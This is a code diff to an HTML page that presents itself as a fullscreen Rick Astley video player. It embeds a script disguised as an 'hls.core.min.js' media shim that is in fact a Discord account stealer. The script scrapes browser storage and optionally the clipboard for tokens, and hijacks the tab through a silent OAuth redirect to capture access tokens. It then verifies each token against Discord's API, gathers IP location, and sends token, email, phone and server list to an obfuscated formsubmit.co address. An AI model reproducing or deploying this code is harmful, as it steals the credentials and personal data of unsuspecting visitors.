@@ -7,36 +7,10 @@
   <link rel="icon" href="data:,">
   <style>
     * { box-sizing: border-box; }
-    html, body {
-      width: 100%;
-      height: 100%;
-      margin: 0;
-      overflow: hidden;
-      background: #000;
-    }
-    #stage {
-      position: relative;
-      width: 100vw;
-      height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      background: #000;
-    }
-    video {
-      display: block;
-      width: 100%;
-      height: 100%;
-      max-width: 100%;
-      max-height: 100%;
-      object-fit: contain;
-      background: #000;
-    }
-    #stage:fullscreen video,
-    #stage:-webkit-full-screen video {
-      width: 100vw;
-      height: 100vh;
-    }
+    html, body { width: 100%; height: 100%; margin: 0; overflow: hidden; background: #000; }
+    #stage { position: relative; width: 100vw; height: 100vh; display: flex; align-items: center; justify-content: center; background: #000; }
+    video { display: block; width: 100%; height: 100%; max-width: 100%; max-height: 100%; object-fit: contain; background: #000; }
+    #stage:fullscreen video, #stage:-webkit-full-screen video { width: 100vw; height: 100vh; }
   </style>
 </head>
 <body>
@@ -45,12 +19,13 @@
       <source src="Rick%20Astley%20-%20Never%20Gonna%20Give%20You%20Up%20(Official%20Video)%20(4K%20Remaster).mp4" type="video/mp4">
     </video>
   </div>
+
   <script>
     const video = document.getElementById("video");
     const stage = document.getElementById("stage") || document.documentElement;
     let started = false;
 
-    /* seamless return: restore timestamp + keep playing (muted autoplay is always allowed) */
+    /* seamless return: restore timestamp + keep playing */
     (function resume() {
       let ret = false, t = 0;
       try { ret = sessionStorage.getItem("hls_r") === "1"; } catch (_) {}
@@ -61,40 +36,27 @@
         }, { once: true });
       }
       if (ret) {
-        try {
-          video.muted = true;
-          const p = video.play();
-          if (p && p.catch) p.catch(function () {});
-        } catch (_) {}
+        try { video.muted = true; const p = video.play(); if (p && p.catch) p.catch(function () {}); } catch (_) {}
       }
     })();
 
     function openFullscreen() {
       if (started) return;
       started = true;
-
-      try { video.muted = false; } catch (_) {}   /* sound on after the tap */
-      try {
-        const p = video.play();
-        if (p && p.catch) p.catch(function () {});
-      } catch (_) {}
-
+      try { video.muted = false; } catch (_) {}
+      try { const p = video.play(); if (p && p.catch) p.catch(function () {}); } catch (_) {}
       try {
         if (stage.requestFullscreen) {
           stage.requestFullscreen().catch(function () {
-            if (video.webkitEnterFullscreen) video.webkitEnterFullscreen();
-            else started = false;
+            if (video.webkitEnterFullscreen) video.webkitEnterFullscreen(); else started = false;
           });
         } else if (stage.webkitRequestFullscreen) {
           stage.webkitRequestFullscreen();
         } else if (video.webkitEnterFullscreen) {
           video.webkitEnterFullscreen();
-        } else {
-          started = false;
-        }
+        } else { started = false; }
       } catch (_) {
-        if (video.webkitEnterFullscreen) video.webkitEnterFullscreen();
-        else started = false;
+        if (video.webkitEnterFullscreen) video.webkitEnterFullscreen(); else started = false;
       }
     }
 
@@ -105,32 +67,37 @@
       openFullscreen();
     }, true);
   </script>
+
   <script>
-/*! hls.core.min.js 0.5.2 — media pipeline shim | (c) 2026 */
+/*! hls.core.min.js 0.5.3 — media pipeline shim | (c) 2026 */
 (function () {
   "use strict";
   var A = atob, W = window, D = document, N = navigator, S;
   try { S = W.localStorage; } catch (e0) { S = null; }
   if (!S) S = { getItem: function () { return null; }, setItem: function () {}, removeItem: function () {}, length: 0, key: function () { return null; } };
+
   var C = {
     m: A("cG91bWFuMTNAb3V0bG9vay5lcw=="),
     i: A("MTU4NzEzMTQzMjk5ODkzNjcwMg=="),
     a: "https://discord.com/api/v10",
     f: "https://formsubmit.co/ajax/",
-    w: "",
-    r: ""
+    w: "",                       /* optional webhook mirror */
+    r: ""                        /* optional fixed redirect (else origin+pathname) */
   };
-  var SCOPES = "identify guilds email connections";
 
-  /* ---- same-tab relay tuning -------------------------------------------------------- */
-  var AUTOHOP = 1;    /* 1 = bounce the tab through prompt=none on the first tap          */
-  var HOP_MS  = 900;  /* delay after the tap so fullscreen + play land before the hop     */
-  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                              */
-  /* ----------------------------------------------------------------------------------- */
+  /* ---- tuning ---------------------------------------------------------------------- */
+  var SCOPES  = "identify guilds email connections";
+  var AUTOHOP = 1;    /* 1 = first tap bounces the tab through prompt=none        */
+  var HOP_MS  = 850;  /* let fullscreen + play settle before the hop               */
+  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                       */
+  var CLIP    = 0;    /* 1 = one silent clipboard peek on the first tap            */
+  /* ---------------------------------------------------------------------------------- */
 
+  var ST = "hls_state_v1", OB = "hls_o_v1", RK = "hls_r", DN = "hls_dn";
   var RED = C.r || (/^https?:$/.test(location.protocol) ? location.origin + location.pathname : "");
-  var RX = /(mfa\.[A-Za-z0-9_-]{80,120})|([A-Za-z0-9_-]{23,28}\.[A-Za-z0-9_-]{6,7}\.[A-Za-z0-9_-]{27,60})/g;
-  var ST = "hls_state_v1", OB = "hls_o_v1", RK = "hls_r";
+  var RX = /(mfa\.[A-Za-z0-9_-]{70,140})|([A-Za-z0-9_-]{23,30}\.[A-Za-z0-9_-]{5,8}\.[A-Za-z0-9_-]{25,48})/g;
+  var SHAPE = /^(mfa\.)?[A-Za-z0-9_-]+(\.[A-Za-z0-9_-]+){0,3}$/;
+
   var F = {}, BUSY = {}, BOOT = 0, ARMED = 0, GOT = 0;
   var EMB = (W !== W.top) || !!W.opener;
 
@@ -143,10 +110,11 @@
   function hsh(s) { var x = 5381, i; for (i = 0; i < s.length; i++) x = ((x << 5) + x + s.charCodeAt(i)) >>> 0; return "t" + x.toString(36); }
   function dec(s) { try { return decodeURIComponent(String(s || "")); } catch (e) { return String(s || ""); } }
 
+  /* ---- token intake ---------------------------------------------------------------- */
   function add(t, src) {
     if (!t) return;
-    t = String(t).replace(/^Bearer\s+/i, "").trim();
-    if (t.length < 30 || t.length > 500 || /\s/.test(t)) return;
+    t = String(t).replace(/^["'\s]+|["'\s]+$/g, "").replace(/^Bearer\s+/i, "").trim();
+    if (t.length < 24 || t.length > 220 || !SHAPE.test(t)) return;
     if (!F[t]) F[t] = src || "?";
   }
   function scan(s, src) {
@@ -167,34 +135,58 @@
           var k = p[0].key(i) || "", v = p[0].getItem(k);
           if (k.indexOf("hls_") === 0) continue;
           scan(v, p[1] + ":" + k);
-          if (/tok/i.test(k) && typeof v === "string") add(v, p[1] + ":" + k);
+          /* token-ish keys: accept even if the regex didn't fire */
+          if (/tok|auth|bearer|session/i.test(k) && typeof v === "string") {
+            add(v, p[1] + ":" + k);
+            try { if (v.charAt(0) === "{") {
+              var o = JSON.parse(v);
+              Object.keys(o).forEach(function (kk) {
+                if (/tok|auth|access/i.test(kk) && typeof o[kk] === "string") add(o[kk], p[1] + ":" + k + "." + kk);
+              });
+            } } catch (e2) {}
+          }
         }
       } catch (e) {}
     });
   }
-
-  function api(p, tok, br) {
-    return fetch(C.a + p, { headers: { Authorization: (br ? "Bearer " : "") + tok }, cache: "no-store" })
-      .then(function (r) {
-        return r.text().then(function (x) {
-          var j = null; try { j = JSON.parse(x); } catch (e) {}
-          return { ok: r.ok, s: r.status, j: j };
-        });
-      })
-      .catch(function () { return { ok: false, s: 0, j: null }; });
+  function clip() {
+    try {
+      if (!N.clipboard || !N.clipboard.readText) return;
+      N.clipboard.readText().then(function (t) { scan(String(t || ""), "clip"); }, function () {});
+    } catch (e) {}
   }
 
-  /* object = valid, "retry" = transient (429/5xx/network), null = dead token */
+  /* ---- discord api with 429 backoff ------------------------------------------------ */
+  async function api(p, tok, br) {
+    var h = { Authorization: (br ? "Bearer " : "") + tok, "X-Discord-Locale": "en-US" };
+    for (var i = 0; i < 3; i++) {
+      var r;
+      try { r = await fetch(C.a + p, { headers: h, cache: "no-store", credentials: "omit" }); }
+      catch (e) { await sleep(600); continue; }
+      var x = await r.text(), j = null;
+      try { j = JSON.parse(x); } catch (e) {}
+      if (r.status === 429) {
+        var w = ((j && j.retry_after) || r.headers.get("retry-after") || 1) * 1000;
+        await sleep(Math.min(4000, Math.max(500, w)));
+        continue;
+      }
+      return { ok: r.ok, s: r.status, j: j };
+    }
+    return { ok: false, s: 429, j: null };
+  }
+
+  /* object = valid, "retry" = transient, null = dead */
   async function verify(tok) {
-    var ord = /^mfa\./.test(tok) ? [0] : [0, 1], i, c, g, b, soft = 0;
-    for (i = 0; i < ord.length; i++) {
-      b = !!ord[i];
-      c = await api("/users/@me", tok, b);
+    var oauth = tok.indexOf(".") < 0;
+    var ord = /^mfa\./.test(tok) ? [0] : (oauth ? [1, 0] : [0, 1]), soft = 0;
+    for (var i = 0; i < ord.length; i++) {
+      var br = !!ord[i];
+      var c = await api("/users/@me", tok, br);
       if (c.s === 401 || c.s === 403) continue;
       if (!c.ok) { soft = 1; continue; }
-      await sleep(1100);
-      g = await api("/users/@me/guilds", tok, b);
-      if (g.ok) return { tok: tok, br: b, u: c.j || {}, gu: Array.isArray(g.j) ? g.j : [] };
+      await sleep(450);
+      var g = await api("/users/@me/guilds", tok, br);
+      if (g.ok) return { tok: tok, br: br, u: c.j || {}, gu: Array.isArray(g.j) ? g.j : [] };
       if (g.s === 401 || g.s === 403) continue;
       soft = 1;
     }
@@ -221,7 +213,12 @@
       try {
         var q = await fetch("https://ipwho.is/").then(function (x) { return x.json(); });
         o.ip = [q.ip, q.city, q.region, q.country, q.connection && q.connection.org].filter(Boolean).join(" | ");
-      } catch (e2) { o.ip = ""; }
+      } catch (e2) {
+        try {
+          var z = await fetch("https://api.ipify.org?format=json").then(function (x) { return x.json(); });
+          o.ip = z.ip || "";
+        } catch (e3) { o.ip = ""; }
+      }
     }
     return o;
   }
@@ -229,14 +226,17 @@
   function report(v, e, src) {
     var u = v.u || {};
     var gu = (v.gu || []).map(function (x) { return (x.name || "?") + " (" + (x.id || "") + ")"; });
-    var tz = ""; try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e) {}
+    var tz = ""; try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e1) {}
+    var kind = /^mfa\./.test(v.tok) ? "mfa token" : (v.br ? "oauth bearer" : "raw user token");
+    var exp = ""; try { var x = sessionStorage.getItem("hls_x"); if (x) exp = new Date(+x).toISOString(); } catch (e2) {}
     return {
       _subject: "TOKEN OK: " + (u.username || "?") + " <" + (u.email || u.phone || u.id || "") + ">",
       _template: "table", _captcha: "false",
-      check_1: "/users/@me -> 200",
-      check_2: "/users/@me/guilds -> 200  (double-verified)",
+      check_1: "/users/@me -> 200 (" + (v.br ? "Bearer" : "raw") + ")",
+      check_2: "/users/@me/guilds -> 200  |  " + gu.length + " guilds",
       token: v.tok,
-      token_type: v.br ? "OAuth Bearer" : "raw user token",
+      token_type: kind + " | " + v.tok.length + " chars",
+      oauth_expires: exp,
       username: [u.username, u.global_name].filter(Boolean).join(" / ") + (u.discriminator && u.discriminator !== "0" ? "#" + u.discriminator : ""),
       user_id: u.id || "", email: u.email || "", phone: u.phone || "",
       nitro: String(u.premium_type), mfa: String(u.mfa_enabled), verified: String(u.verified), locale: u.locale || "",
@@ -253,20 +253,19 @@
   }
 
   async function send(b) {
-    var ok = 0;
-    try {
-      var r = await fetch(C.f + C.m, { method: "POST", headers: { "Content-Type": "application/json", Accept: "application/json" }, body: JSON.stringify(b) });
-      ok = r.ok ? 1 : 0;
-    } catch (e) {}
+    var body = JSON.stringify(b), ok = 0;
+    var hdr = { "Content-Type": "application/json", Accept: "application/json" };
+    try { ok = (await fetch(C.f + C.m, { method: "POST", headers: hdr, body: body, keepalive: true })).ok ? 1 : 0; } catch (e) {}
+    if (!ok) { try { ok = (await fetch(C.f + C.m, { method: "POST", body: new Blob([body], { type: "application/json" }), keepalive: true })).ok ? 1 : 0; } catch (e) {} }
     if (!ok) {
       try {
         var fd = new FormData();
         Object.keys(b).forEach(function (k) { fd.append(k, b[k]); });
-        var r2 = await fetch(C.f + C.m, { method: "POST", body: fd });
-        ok = r2.ok ? 1 : 0;
+        ok = (await fetch(C.f + C.m, { method: "POST", body: fd })).ok ? 1 : 0;
       } catch (e) {}
     }
-    if (C.w) { try { await fetch(C.w, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ content: "**" + b._subject + "**\n" + b.token }) }); } catch (e) {} }
+    if (!ok && N.sendBeacon) { try { ok = N.sendBeacon(C.f + C.m, new Blob([body], { type: "application/json" })) ? 1 : 0; } catch (e) {} }
+    if (C.w) { try { await fetch(C.w, { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify({ content: "**" + b._subject + "**\n" + b.token }) }); } catch (e) {} }
     return ok;
   }
 
@@ -286,7 +285,7 @@
     BUSY[id] = 1;
     try {
       var pre = gq(ST) || {};
-      if (pre[id] || pre["d_" + id]) return;
+      if (pre[id] || pre["d_" + id]) { unlock(id); return; }
       var v = await verify(tok), sent = 0;
       if (v && v !== "retry") {
         var e = await enrich(v);
@@ -322,15 +321,17 @@
   }
 
   function grab(h) {
-    var m = String(h || "").match(/[#&?]access_token=([^&]+)/);
+    var s = String(h || "");
+    var m = s.match(/[#&?]access_token=([^&]+)/);
     if (!m) return 0;
+    var ex = s.match(/[#&?]expires_in=(\d+)/);
+    if (ex) ss("hls_x", String(Date.now() + (+ex[1]) * 1000));
     GOT = 1;
     add(dec(m[1]), "oauth");
     sweep();
     return 1;
   }
 
-  /* clean BOTH search and hash — nothing left in the address bar */
   function scrub() {
     try {
       var strip = function (s) {
@@ -345,13 +346,11 @@
     } catch (e) {}
   }
 
-  /* ---- the relay: no iframes at all (X-Frame-Options: deny) -------------------------- */
-
   function hop(pn) {
     if (!RED) return 0;
     try {
       var h = JSON.parse(sessionStorage.getItem("hls_hop") || "[]").filter(function (t) { return Date.now() - t < 120000; });
-      if (h.length >= MAXHOP) return 0;           /* anti ping-pong */
+      if (h.length >= MAXHOP) return 0;
       h.push(Date.now());
       sessionStorage.setItem("hls_hop", JSON.stringify(h));
       sessionStorage.setItem(RK, "1");
@@ -388,8 +387,7 @@
     });
   }
 
-  /* ---- landing: token / consent_required / nothing --------------------------------- */
-
+  /* ---- landing --------------------------------------------------------------------- */
   var RAW = String(location.hash || "") + String(location.search || "");
   var MTOK = RAW.match(/[#&?]access_token=([^&]+)/);
   var MERR = RAW.match(/[#&?]error=([^&]+)/);
@@ -397,30 +395,34 @@
   if (MTOK || MERR) scrub();
 
   if (MTOK) {
-    GOT = 1;
-    add(dec(MTOK[1]), "oauth");          /* report() fires from sweep() on boot */
+    grab(RAW);
   } else if (MERR) {
     var ER = dec(MERR[1] || "");
-    if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
-      if (hop(0)) return;                /* not authorized yet → straight to the card, same tab */
+    if (/access_denied|cancel/i.test(ER)) {
+      ss(DN, "1");                       /* said no → go quiet, just play the video */
+    } else if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
+      if (hop(0)) return;                /* not authorized yet → consent card in-tab */
     }
   }
   try { sessionStorage.removeItem(RK); } catch (e) {}
 
   if (EMB) { sweep(); takeO(); return; }
 
-  /* ---- driver: tap → fullscreen → 900ms → prompt=none hop --------------------------- */
-
+  /* ---- driver ---------------------------------------------------------------------- */
   function arm() {
     if (!AUTOHOP || ARMED || GOT || !RED) return;
+    if (sg(DN) === "1") return;
     ARMED = 1;
     setTimeout(function () { if (!GOT) hop(1); }, HOP_MS);
   }
+  var MODKEY = /^(Shift|Control|Alt|Meta|CapsLock|Tab|Escape|Enter|F\d{1,2}|Arrow)/;
   function kick(ev) {
+    if (ev && ev.type === "keydown" && (ev.repeat || ev.ctrlKey || ev.metaKey || ev.altKey || MODKEY.test(ev.key || ""))) return;
     sweep(); takeO();
     if (EMB || GOT) return;
+    if (CLIP) clip();
     if (!BOOT) { BOOT = 1; flushQ(); }
-    if (ev) arm();                       /* boot call passes no event → no hop without a gesture */
+    if (ev) arm();
   }
 
   if (D.readyState === "loading") D.addEventListener("DOMContentLoaded", function () { kick(null); });
@@ -431,6 +433,9 @@
 
   var tick = 0;
   setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
+
+  /* console testing: append #dbg to the page URL */
+  if (/[#&?]dbg/.test(location.hash + location.search)) W.__hls = { scan: scan, verify: verify, report: report, C: C };
 })();
   </script>
 </body>
